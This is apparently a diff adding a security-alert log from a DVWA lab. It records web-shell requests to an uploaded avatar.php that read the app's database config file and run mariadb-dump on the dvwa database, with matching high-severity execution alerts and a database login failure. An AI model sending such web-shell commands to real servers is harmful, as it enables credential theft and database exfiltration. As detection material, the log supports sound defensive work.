@@ -1,0 +1,10 @@
+# hàng Discord WEB01 + DB01 kể từ 1794813365
+Src,Level,What,Tc,ClientId
+Apache,WebShellCall,10.81.11.50 GET /dvwa/hackable/uploads/avatar.php?c=cat+%2Fvar%2Fwww%2Fhtml%2Fdvwa%2Fconfig%2Fconfig.inc.php -> 200,1794813366,C.f14c074960881283
+Apache,WebShellCall,10.81.11.50 GET /dvwa/hackable/uploads/avatar.php?c=mariadb+-h+10.10.20.20+-u+dvwa+-pwrong+-e+select+1 -> 200,1794813366,C.f14c074960881283
+Apache,WebShellCall,10.81.11.50 GET /dvwa/hackable/uploads/avatar.php?c=mariadb-dump+-h+10.10.20.20+-u+dvwa+-p***REDACTED***+dvwa -> 200,1794813366,C.f14c074960881283
+WebShellExec,high,www-data chạy sh -c -- cat /var/www/html/dvwa/config/config.inc.php,1794813365,C.f14c074960881283
+WebShellExec,high,www-data chạy sh -c -- mariadb -h 10.10.20.20 -u dvwa -pwrong -e select 1,1794813365,C.f14c074960881283
+WebShellExec,high,www-data chạy sh -c -- mariadb-dump -h 10.10.20.20 -u dvwa -p***REDACTED*** dvwa,1794813365,C.f14c074960881283
+WebShellExec,high,www-data chạy mariadb-dump -h 10.10.20.20 -u dvwa -p***REDACTED*** dvwa,1794813365,C.f14c074960881283
+MariaDB,AuthFail,"		    78 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)",1794813368,C.7cb4902ab751c615
